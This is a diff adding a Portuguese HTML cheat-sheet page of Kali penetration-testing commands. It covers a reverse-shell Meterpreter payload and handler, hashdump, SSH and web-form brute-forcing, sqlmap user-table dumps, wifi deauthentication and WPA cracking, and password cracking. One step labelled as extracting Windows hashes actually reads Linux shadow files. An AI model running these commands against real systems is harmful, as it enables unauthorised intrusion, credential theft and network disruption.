@@ -1,0 +1,409 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔥 MANUAL DEFINITIVO - ARSENAL PENTEST KALI 🔥</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Courier+Prime:wght@400;700&display=swap');
+        
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            background: #000;
+            color: #00ff41;
+            font-family: 'Courier Prime', monospace;
+            line-height: 1.6;
+            overflow-x: hidden;
+        }
+        
+        /* MATRIX BACKGROUND */
+        canvas {
+            position: fixed;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            z-index: -1; opacity: 0.08;
+        }
+        
+        .container {
+            max-width: 1000px;
+            margin: 0 auto;
+            padding: 30px;
+        }
+        
+        .header {
+            text-align: center;
+            background: linear-gradient(45deg, #00ff41, #00aa2a, #004400);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            padding: 40px 0;
+            border-bottom: 3px solid #00ff41;
+            margin-bottom: 50px;
+        }
+        
+        h1 {
+            font-family: 'Orbitron', monospace;
+            font-size: 2.8em;
+            font-weight: 900;
+            letter-spacing: 5px;
+            text-shadow: 0 0 30px #00ff41;
+            margin-bottom: 10px;
+            animation: glitch 2s infinite;
+        }
+        
+        @keyframes glitch {
+            0%, 100% { transform: translate(0); }
+            20% { transform: translate(-2px, 2px); }
+            40% { transform: translate(2px, -2px); }
+            60% { transform: translate(-2px, -2px); }
+        }
+        
+        .manual {
+            background: rgba(0,20,0,0.9);
+            border: 2px solid #00ff41;
+            border-radius: 10px;
+            margin-bottom: 40px;
+            overflow: hidden;
+            box-shadow: 0 0 30px rgba(0,255,65,0.5);
+        }
+        
+        .manual-title {
+            background: #001a00;
+            color: #00ff41;
+            padding: 20px;
+            font-size: 1.6em;
+            font-weight: 700;
+            text-align: center;
+            border-bottom: 2px solid #00ff41;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        
+        .step {
+            padding: 25px 30px;
+            border-bottom: 1px solid #003300;
+            position: relative;
+        }
+        
+        .step:last-child { border-bottom: none; }
+        
+        .step-header {
+            font-size: 1.3em;
+            font-weight: 700;
+            color: #00ff41;
+            margin-bottom: 15px;
+            padding-left: 50px;
+            position: relative;
+        }
+        
+        .step-header::before {
+            content: 'PASSO ' attr(data-step) ':';
+            position: absolute;
+            left: 0;
+            top: 0;
+            background: #00ff41;
+            color: #000;
+            width: 45px;
+            height: 45px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: bold;
+            font-size: 0.9em;
+        }
+        
+        .command {
+            background: #001100;
+            border-left: 4px solid #00ff41;
+            padding: 20px;
+            margin: 15px 0;
+            font-family: 'Courier Prime', monospace;
+            font-size: 1.1em;
+            border-radius: 5px;
+            position: relative;
+        }
+        
+        .command::before {
+            content: 'kali@kali:~$ ';
+            color: #00aa2a;
+            font-weight: bold;
+        }
+        
+        .output {
+            background: #000a00;
+            padding: 15px;
+            margin: 10px 0;
+            border-radius: 5px;
+            font-size: 1em;
+            color: #00aa2a;
+            border-left: 3px solid #00aa2a;
+        }
+        
+        .warning {
+            background: rgba(255,165,0,0.1);
+            border-left-color: #ffaa00;
+        }
+        
+        .warning .step-header::before {
+            background: #ffaa00;
+            color: #000;
+        }
+        
+        .commands-list {
+            background: #001100;
+            padding: 15px;
+            border-radius: 5px;
+            margin: 10px 0;
+        }
+        
+        .commands-list li {
+            margin: 8px 0;
+            color: #00ff41;
+        }
+        
+        .footer {
+            text-align: center;
+            padding: 30px;
+            color: #00aa2a;
+            border-top: 2px solid #00ff41;
+            margin-top: 50px;
+        }
+        
+        @media (max-width: 768px) {
+            .container { padding: 15px; }
+            h1 { font-size: 2.2em; }
+            .manual-title { font-size: 1.3em; }
+        }
+    </style>
+</head>
+<body>
+    <canvas id="matrix"></canvas>
+    
+    <div class="container">
+        <div class="header">
+            <h1>ARSENAL PENTEST KALI</h1>
+            <h2>MANUAIS DEFINITIVOS - PASSO A PASSO</h2>
+        </div>
+
+        <!-- NMAP -->
+        <div class="manual">
+            <div class="manual-title">🔍 NMAP - SCAN COMPLETO</div>
+            <div class="step">
+                <div class="step-header" data-step="1">DESCOVER IP LOCAL</div>
+                <div class="command">ip a</div>
+                <div class="output">inet 192.168.1.100/24 brd 192.168.1.255 scope global eth0</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">SCAN RÁPIDO TOP PORTS</div>
+                <div class="command">nmap -sV -sC -T4 --top-ports 100 192.168.1.0/24</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">SCAN COMPLETO AGRESSIVO</div>
+                <div class="command">nmap -sC -sV -p- -T4 --script vuln 192.168.1.105</div>
+            </div>
+            <div class="step warning">
+                <div class="step-header" data-step="4">STEALTH SCAN</div>
+                <div class="command">nmap -sS -T2 -f --randomize-hosts -p 80,443 192.168.1.0/24</div>
+            </div>
+        </div>
+
+        <!-- METASPLOIT -->
+        <div class="manual">
+            <div class="manual-title">⚔️ METASPLOIT - REVERSE SHELL</div>
+            <div class="step">
+                <div class="step-header" data-step="1">GERAR PAYLOAD</div>
+                <div class="command">msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe -o shell.exe</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">INICIAR MSFCONSOLE</div>
+                <div class="command">msfconsole</div>
+                <div class="output">msf6 ></div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">CONFIG HANDLER</div>
+                <div class="commands-list">
+                    <li>use exploit/multi/handler</li>
+                    <li>set PAYLOAD windows/meterpreter/reverse_tcp</li>
+                    <li>set LHOST 0.0.0.0</li>
+                    <li>set LPORT 4444</li>
+                    <li>run</li>
+                </div>
+                <div class="output">Started reverse TCP handler on 0.0.0.0:4444</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="4">METERPRETER SHELL</div>
+                <div class="commands-list">
+                    <li>sysinfo</li>
+                    <li>screenshot</li>
+                    <li>hashdump</li>
+                    <li>shell</li>
+                </div>
+            </div>
+        </div>
+
+        <!-- HYDRA -->
+        <div class="manual">
+            <div class="manual-title">🔨 HYDRA - BRUTEFORCE</div>
+            <div class="step">
+                <div class="step-header" data-step="1">WORDLIST PASS</div>
+                <div class="command">gunzip /usr/share/wordlists/rockyou.txt.gz</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">HTTP FORM</div>
+                <div class="command">hydra -l admin -P rockyou.txt target.com http-post-form "/login.php:username=^USER^&password=^PASS^:F=incorrect" -t 50</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">SSH BRUTE</div>
+                <div class="command">hydra -l root -P rockyou.txt 192.168.1.105 ssh</div>
+            </div>
+        </div>
+
+        <!-- SQLMAP -->
+        <div class="manual">
+            <div class="manual-title">💉 SQLMAP - SQL INJECTION</div>
+            <div class="step">
+                <div class="step-header" data-step="1">TESTE BÁSICO</div>
+                <div class="command">sqlmap -u "http://target.com/page.php?id=1" --batch --dbs</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">DUMP DATABASE</div>
+                <div class="command">sqlmap -u "http://target.com/page.php?id=1" -D banco --tables</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">DUMP USERS/PASS</div>
+                <div class="command">sqlmap -u "http://target.com/page.php?id=1" -D banco -T users --dump --batch</div>
+            </div>
+        </div>
+
+        <!-- GOBUSTER -->
+        <div class="manual">
+            <div class="manual-title">🌐 GOBUSTER - DIRECTORY BUSTING</div>
+            <div class="step">
+                <div class="step-header" data-step="1">DIRECTORIES</div>
+                <div class="command">gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt -t 50</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">SUBDOMAINS</div>
+                <div class="command">gobuster dns -d target.com -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt</div>
+            </div>
+        </div>
+
+        <!-- JOHN/HASHCAT -->
+        <div class="manual">
+            <div class="manual-title">🔓 JOHN & HASHCAT - CRACKING</div>
+            <div class="step">
+                <div class="step-header" data-step="1">EXTRAIR HASHES WINDOWS</div>
+                <div class="command">unshadow /etc/passwd /etc/shadow > hashes.txt</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">JOHN CRACK MD5</div>
+                <div class="command">john --format=raw-md5 --wordlist=rockyou.txt hashes.txt</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">HASHCAT GPU NTLM</div>
+                <div class="command">hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -w 4</div>
+            </div>
+        </div>
+
+        <!-- AIRCRACK -->
+        <div class="manual">
+            <div class="manual-title">📡 AIRCRACK-NG - WIFI WPA2</div>
+            <div class="step">
+                <div class="step-header" data-step="1">MODO MONITOR</div>
+                <div class="command">airmon-ng start wlan0</div>
+                <div class="output">wlan0mon</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">SCAN REDES</div>
+                <div class="command">airodump-ng wlan0mon</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">DEAUTH + CAPTURE</div>
+                <div class="commands-list">
+                    <li>airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon</li>
+                    <li>aireplay-ng -0 10 -a AA:BB:CC:DD:EE:FF wlan0mon</li>
+                </div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="4">CRACK WPA</div>
+                <div class="command">aircrack-ng -w rockyou.txt capture-01.cap</div>
+            </div>
+        </div>
+
+        <!-- NUCLEI -->
+        <div class="manual">
+            <div class="manual-title">🎯 NUCLEI - VULNERABILIDADES</div>
+            <div class="step">
+                <div class="step-header" data-step="1">UPDATE TEMPLATES</div>
+                <div class="command">nuclei -update-templates</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">SCAN URL</div>
+                <div class="command">nuclei -u http://target.com -t cves/</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="3">SCAN MASSIVO</div>
+                <div class="command">nuclei -l targets.txt -t /root/nuclei-templates/</div>
+            </div>
+        </div>
+
+        <!-- WIRESHARK/TCPDUMP -->
+        <div class="manual">
+            <div class="manual-title">📊 TCPDUMP & TSHARK</div>
+            <div class="step">
+                <div class="step-header" data-step="1">CAPTURE TRÁFEGO</div>
+                <div class="command">tcpdump -i eth0 -w capture.pcap host 192.168.1.105</div>
+            </div>
+            <div class="step">
+                <div class="step-header" data-step="2">FILTRAR HTTP</div>
+                <div class="command">tshark -r capture.pcap -Y "http.request" -T fields -e http.request.uri -e http.request.full_uri</div>
+            </div>
+        </div>
+
+        <div class="footer">
+            <h3>🚀 AUTORIZADO | CONTAINERS ISOLADOS | 2026 🚀</h3>
+            <p>Todas ferramentas Kali Linux pré-instaladas | Pentest autorizado</p>
+        </div>
+    </div>
+
+    <script>
+        // MATRIX EFFECT
+        const canvas = document.getElementById('matrix');
+        const ctx = canvas.getContext('2d');
+        
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+        
+        const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789アィイゥウェエォオカガキギクグケゲコゴサザシジスズセゼソゾタダチヂッツヅテデトドナニヌネノハバパヒビピフブプヘベペホボポマミムメモャヤュユョヨラリルレロヮワヰヱヲン';
+        const fontSize = 14;
+        const columns = canvas.width / fontSize;
+        const drops = Array(Math.floor(columns)).fill(1);
+        
+        function draw() {
+            ctx.fillStyle = 'rgba(0,0,0,0.05)';
+            ctx.fillRect(0,0,canvas.width,canvas.height);
+            
+            ctx.fillStyle = '#00ff41';
+            ctx.font = `${fontSize}px monospace`;
+            
+            for(let i=0; i<drops.length; i++) {
+                const text = chars[Math.floor(Math.random()*chars.length)];
+                ctx.fillText(text, i*fontSize, drops[i]*fontSize);
+                
+                if(drops[i]*fontSize > canvas.height && Math.random()>0.975)
+                    drops[i] = 0;
+                drops[i]++;
+            }
+        }
+        
+        setInterval(draw, 50);
+        
+        window.addEventListener('resize', () => {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+    </script>
+</body>
+</html>
